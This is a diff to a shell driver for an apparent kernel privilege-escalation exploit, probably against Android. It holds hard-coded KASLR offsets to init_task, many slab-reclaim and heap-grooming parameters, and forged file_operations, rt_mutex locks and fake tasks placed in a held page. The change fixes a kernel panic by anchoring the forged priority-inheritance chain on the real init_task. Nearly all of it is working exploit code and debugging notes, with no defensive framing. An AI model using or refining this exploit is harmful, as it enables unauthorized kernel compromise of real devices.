@@ -89,11 +89,12 @@ hexadd() {
   printf "0x%s" "$r"
 }
 MISC=$(hexadd "$BASE" 0x2CE51E8); TREE_A=$(hexadd "$MISC" 0x308); TREE_B=$(hexadd "$MISC" -8); INIT_TASK=$(hexadd "$BASE" 0x2BAF9C0)
-# The holder always shapes the in-page fake task; the waiter value handed to the
-# hybrid must be that fake task too, so the forged PI chain never anchors on the
-# live init_task.  GL_WAITER_TASK_MODE=init-task restores the old behaviour.
+# The waiter task handed to the hybrid must be the real init_task.  The
+# ownerless lock exit in rt_mutex_adjust_prio_chain() calls
+# wake_up_process(waiter->task); a fake task in the skb page has no valid
+# sched_class and panics the kernel there (stage-b on 2026-12-27).
 WAITER_MODE=${GL_WAITER_TASK_MODE:-init-task}
-HENV="IONSTACK_KASLR_BASE=$BASE IONSTACK_STAGE=fops-page-hold IONSTACK_PAGE_HOLD_SEC=${GL_PAGE_HOLD_SEC:-86400} IONSTACK_KS_COLLISIONS=8 IONSTACK_KS_THREADS=8 IONSTACK_RECLAIM_CORE=1 IONSTACK_RECLAIM_PARTIAL_SLABS=18 IONSTACK_RECLAIM_SPLICE_ORDER_GATE=1 IONSTACK_RECLAIM_REQUIRE_ORDER3=0 IONSTACK_RECLAIM_PFN_IDENTITY=0 IONSTACK_RECLAIM_RELEASE_PREPARE_EARLY=1 IONSTACK_RECLAIM_TARGET_LAST=1 IONSTACK_RECLAIM_PRETARGET_SENDS=0 IONSTACK_RECLAIM_PRETARGET_HOLD=1 IONSTACK_RECLAIM_PRETARGET_LATE=1 IONSTACK_RECLAIM_POSTTARGET_SEARCH=1 IONSTACK_RECLAIM_POSTTARGET_SENDS=8192 IONSTACK_RECLAIM_POSTTARGET_MAX_SOCKETS=32 IONSTACK_RECLAIM_VALIDATE_CONTENT=1 IONSTACK_RECLAIM_REQUIRE_CONTENT=1 IONSTACK_FOPS_PI_WAITERS=0 IONSTACK_FOPS_PI_LEFTMOST=0 IONSTACK_FOPS_PI_NODE_SAFE=0 IONSTACK_FOPS_PI_RB_SHAPE=target-right IONSTACK_FOPS_LOCK_OWNER_MODE=${GL_LOCK_OWNER_MODE:-init-task} IONSTACK_T878U_ALLOW_OWNERLESS_PI=1 IONSTACK_FOPS_LOCK_WAITERS=1 IONSTACK_FOPS_WAIT_LOCK_WORD=0 IONSTACK_FOPS_WAITER_PRIO=100 IONSTACK_FOPS_WAITER_TASK_MODE=$WAITER_MODE"
+HENV="IONSTACK_KASLR_BASE=$BASE IONSTACK_STAGE=fops-page-hold IONSTACK_PAGE_HOLD_SEC=${GL_PAGE_HOLD_SEC:-86400} IONSTACK_KS_COLLISIONS=8 IONSTACK_KS_THREADS=8 IONSTACK_RECLAIM_CORE=1 IONSTACK_RECLAIM_PARTIAL_SLABS=18 IONSTACK_RECLAIM_SPLICE_ORDER_GATE=1 IONSTACK_RECLAIM_REQUIRE_ORDER3=0 IONSTACK_RECLAIM_PFN_IDENTITY=0 IONSTACK_RECLAIM_RELEASE_PREPARE_EARLY=1 IONSTACK_RECLAIM_TARGET_LAST=1 IONSTACK_RECLAIM_PRETARGET_SENDS=0 IONSTACK_RECLAIM_PRETARGET_HOLD=1 IONSTACK_RECLAIM_PRETARGET_LATE=1 IONSTACK_RECLAIM_POSTTARGET_SEARCH=1 IONSTACK_RECLAIM_POSTTARGET_SENDS=8192 IONSTACK_RECLAIM_POSTTARGET_MAX_SOCKETS=32 IONSTACK_RECLAIM_VALIDATE_CONTENT=1 IONSTACK_RECLAIM_REQUIRE_CONTENT=1 IONSTACK_FOPS_PI_WAITERS=0 IONSTACK_FOPS_PI_LEFTMOST=0 IONSTACK_FOPS_PI_NODE_SAFE=0 IONSTACK_FOPS_PI_RB_SHAPE=target-right IONSTACK_FOPS_LOCK_OWNER_MODE=${GL_LOCK_OWNER_MODE:-none} IONSTACK_T878U_ALLOW_OWNERLESS_PI=1 IONSTACK_FOPS_LOCK_WAITERS=1 IONSTACK_FOPS_WAIT_LOCK_WORD=0 IONSTACK_FOPS_WAITER_PRIO=100 IONSTACK_FOPS_WAITER_TASK_MODE=$WAITER_MODE"
 [ -n "${GL_PAGE_OBSERVE:-}" ] && HENV="$HENV IONSTACK_PAGE_OBSERVE=$GL_PAGE_OBSERVE"
 [ -n "${GL_PAGE_OBSERVE_WAITERS:-}" ] && HENV="$HENV IONSTACK_PAGE_OBSERVE_WAITERS=$GL_PAGE_OBSERVE_WAITERS"
 HENV="$HENV IONSTACK_PAGE_OBSERVE_LOG=/data/local/tmp/gl/page-observe.log"
@@ -141,20 +142,15 @@ FAKE_TASK=$(echo "$HOLD" | sed -n "s/.* fake_task=\([0-9a-f]*\).*/0x\1/p")
 # absent, 0 and 0xf.  The runs that reached chain1-armed/parent-trigger all
 # stamped init_task, so the waiter task is pinned to init_task and the holder
 # field is only reported for the record.
-WAITER_MODE=${GL_WAITER_TASK_MODE:-fake-task}
-if [ "$WAITER_MODE" = "fake-task" ] && [ -n "$FAKE_FOPS" ]; then
-  # The payload builds an in-page fake task at payload_base + 0x3200, which is
-  # fake_fops + 0x2200 (0x3200 - FOPS_OFF 0x1000).  Stamping that address keeps
-  # the forged PI chain inside the held page, so rt_mutex_adjust_prio_chain never
-  # locks a live task's pi_lock.  That is what makes the requeue survivable:
-  # runs with requeue landing plus init_task died ~2 s after the park, while the
-  # copyout itself is not fatal.
-  WAITER_TASK=$(hexadd "$FAKE_FOPS" 0x2200)
-  echo "[gl] waiter-task mode=fake-task value=$WAITER_TASK from fake_fops=$FAKE_FOPS"
-else
-  WAITER_TASK=$INIT_TASK
-  WAITER_MODE=init-task
-fi
+#
+# Do not switch this back to the in-page fake task.  Both hybrid locks end up
+# ownerless (the payload always shapes fake_lock2 with owner=0), and the
+# ownerless exit in rt_mutex_adjust_prio_chain() calls
+# wake_up_process(rt_mutex_top_waiter(lock)->task).  With the fake task there,
+# the scheduler dereferences fake sched_class fields and panics.  init_task is
+# a real task, so the same wake is harmless.
+WAITER_TASK=$INIT_TASK
+WAITER_MODE=init-task
 [ -n "$FAKE_TASK" ] && [ "$FAKE_TASK" != "$INIT_TASK" ] && \
   echo "[gl] note: holder fake_task=$FAKE_TASK (derived value used instead)"
 echo "[gl] holder-ready t=$(STAMP) fake_fops=$FAKE_FOPS fake_lock=$FAKE_LOCK fake_lock2=$FAKE_LOCK2 fake_task=${FAKE_TASK:-none} waiter_task=$WAITER_TASK waiter_mode=$WAITER_MODE"
